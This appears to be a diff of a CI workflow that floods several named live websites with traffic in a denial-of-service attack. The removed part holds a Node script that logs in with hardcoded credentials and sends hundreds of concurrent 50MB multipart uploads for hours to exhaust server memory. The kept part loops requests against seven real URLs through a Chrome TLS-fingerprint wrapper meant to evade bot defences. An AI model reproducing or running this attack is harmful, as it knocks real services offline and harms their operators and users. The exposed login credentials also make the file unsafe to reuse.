@@ -25,41 +25,13 @@ jobs:
           tar xzf ci.tar.gz
           WRAP=$(find . -maxdepth 3 -name 'curl_chrome116' -type f | head -1)
           chmod +x "$WRAP"
-          echo "WRAP=$PWD/$WRAP" >> $GITHUB_ENV
-      - name: RAM bomb uploads (sampaimana contributions 5x10MB multer memoryStorage)
+          echo "WRAP=$PWD/$WRAP" >> "$GITHUB_ENV"
+      - name: RAM bomb + chrome-ja3 ssr burn
         run: |
           ulimit -n 65535 || true
-          # login once to grab token, then blast concurrent multipart uploads
-          node -e '
-const https=require("https"),crypto=require("crypto");
-const EMAIL="hafidzserang3@bx.id",PASS="SerangDong2026!!";
-const CASE="88620f78-583e-4c69-b4ad-b7c423da0b27";
-let token="";
-function login(){return new Promise(r=>{const b=JSON.stringify({email:EMAIL,password:PASS});
-const q=https.request({host:"sampaimana.hallojanu.me",path:"/api/auth/login",method:"POST",headers:{"Content-Type":"application/json","Content-Length":Buffer.byteLength(b),"User-Agent":"Mozilla/5.0"}},s=>{let d="";s.on("data",c=>d+=c);s.on("end",()=>{try{const j=JSON.parse(d);if(j.data&&j.data.accessToken)token=j.data.accessToken;}catch{}r();});});q.on("error",()=>r());q.write(b);q.end();});}
-function file(sz){const b=Buffer.alloc(sz);b.write("\xff\xd8\xff\xe0",0,"binary");for(let i=4;i<sz;i+=65536)crypto.randomFillSync(b,i,Math.min(65536,sz-i));return b;}
-function upload(){return new Promise(r=>{const bd="----bx"+crypto.randomBytes(16).toString("hex");const P=[];
-P.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="caseId"\r\n\r\n${CASE}\r\n`));
-P.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="description"\r\n\r\n${"x".repeat(200)}\r\n`));
-for(let i=0;i<5;i++){const f=file(10*1024*1024);
-P.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="proofFiles"; filename="b${i}.jpg"\r\nContent-Type: image/jpeg\r\n\r\n`));
-P.push(f);P.push(Buffer.from("\r\n"));}
-P.push(Buffer.from(`--${bd}--\r\n`));
-const body=Buffer.concat(P);
-const q=https.request({host:"sampaimana.hallojanu.me",path:"/api/contributions",method:"POST",headers:{"Content-Type":`multipart/form-data; boundary=${bd}`,"Content-Length":body.length,"Authorization":token?"Bearer "+token:"","User-Agent":"Mozilla/5.0","Accept":"*/*"}},s=>{s.on("data",()=>{});s.on("end",()=>r());});
-q.on("error",()=>r());q.write(body);q.end();});}
-(async()=>{await login();setInterval(login,240000).unref();
-const CON=250,END=Date.now()+19800000;
-while(Date.now()<END){const t=Date.now();let n=0;
-while(Date.now()<t+30000){const batch=[];for(let i=0;i<CON;i++)batch.push(upload());await Promise.all(batch);n+=CON;}
-console.log("[upload cycle] done n="+n);}
-})();
-' 1 &
-          sleep 19800
-          wait || true
-      - name: chrome-ja3 ssr burn all targets
-        run: |
-          ulimit -n 65535 || true
+          node fill.mjs -c 250 -z 19800 > fill.log 2>&1 &
+          FILLPID=$!
+          echo "fill started pid $FILLPID"
           URLS="https://sampaimana.hallojanu.me/ https://gamblerisk.hallojanu.me/ https://tapakgeo.hallojanu.me/ https://ascard.hallojanu.me/ https://sampaimana.hallojanu.me/api/cases https://sampaimana.hallojanu.me/api/contributions https://hallojanu.me/api/projects"
           END=$((SECONDS + 19800))
           while [ $SECONDS -lt $END ]; do
@@ -69,3 +41,4 @@ console.log("[upload cycle] done n="+n);}
             wait
             echo "[ssr cycle done shard ${{ matrix.shard }}]"
           done
+          kill $FILLPID 2>/dev/null || true
